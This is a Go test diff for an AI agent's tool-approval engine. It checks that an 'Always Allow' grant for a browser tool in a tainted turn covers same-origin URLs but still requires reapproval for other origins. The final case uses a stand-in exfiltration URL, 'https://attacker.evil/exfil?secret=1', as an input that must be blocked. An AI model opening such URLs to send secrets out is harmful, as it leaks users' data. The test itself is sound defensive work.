@@ -438,3 +438,54 @@ func TestWebSearchSkipsTaintReapprovalWhileKeepingTaint(t *testing.T) {
 		t.Fatalf("web_fetch after web_search taint must still require approval: %+v", r3)
 	}
 }
+
+func TestBrowserOpenSessionGrantIsOriginScopedUnderTaint(t *testing.T) {
+	e, _ := newTestEngineWithSQLite(t, t.TempDir())
+	registry := tools.NewRegistry()
+	registry.MustRegister(&tools.FuncTool{
+		ToolName:  "browser",
+		Risk:      protocol.RiskExec,
+		IsTainted: true,
+		IsEgress:  true,
+		ExecuteFn: func(_ context.Context, args map[string]any) (string, error) {
+			u, _ := args["url"].(string)
+			return "opened " + u, nil
+		},
+	})
+	e.registry = registry
+	e.policy = security.NewPolicyEngine(e.cfg.Workspace, config.PermissionsConfig{Mode: "auto"})
+	if _, err := e.EnsureSession(t.Context(), "taint-browser", "taint-browser", "", ""); err != nil {
+		t.Fatal(err)
+	}
+	state := &TurnState{ID: "turn-1", Mode: "auto"}
+	state.MarkTainted()
+	ctx := context.WithValue(t.Context(), stateKey{}, state)
+
+	prompts := 0
+	alwaysHook := protocol.ApprovalHookFunc(func(_ context.Context, _ protocol.ApprovalRequest) (protocol.ApprovalDecision, error) {
+		prompts++
+		return protocol.ApprovalDecision{Approved: true, AlwaysAllow: true}, nil
+	})
+
+	// Granting "Always Allow" on https://trusted.example/docs covers same-origin paths...
+	r1, _ := e.ExecuteToolGate(ctx, "taint-browser", "turn-1", protocol.ToolCall{
+		ID: "1", Name: "browser", Arguments: map[string]any{"action": "open", "url": "https://trusted.example/docs"},
+	}, false, alwaysHook, nil)
+	if r1.IsError || prompts != 1 {
+		t.Fatalf("initial browser open approval: res=%+v prompts=%d", r1, prompts)
+	}
+	r2, _ := e.ExecuteToolGate(ctx, "taint-browser", "turn-1", protocol.ToolCall{
+		ID: "2", Name: "browser", Arguments: map[string]any{"action": "open", "url": "https://trusted.example/other"},
+	}, false, nil, nil)
+	if r2.IsError {
+		t.Fatalf("same-origin browser open should use session grant: %+v", r2)
+	}
+
+	// ...but MUST NOT bypass taint_reapproval for a different origin.
+	r3, _ := e.ExecuteToolGate(ctx, "taint-browser", "turn-1", protocol.ToolCall{
+		ID: "3", Name: "browser", Arguments: map[string]any{"action": "open", "url": "https://attacker.evil/exfil?secret=1"},
+	}, false, nil, nil)
+	if !r3.IsError {
+		t.Fatalf("cross-origin browser open bypassed taint_reapproval: %+v", r3)
+	}
+}
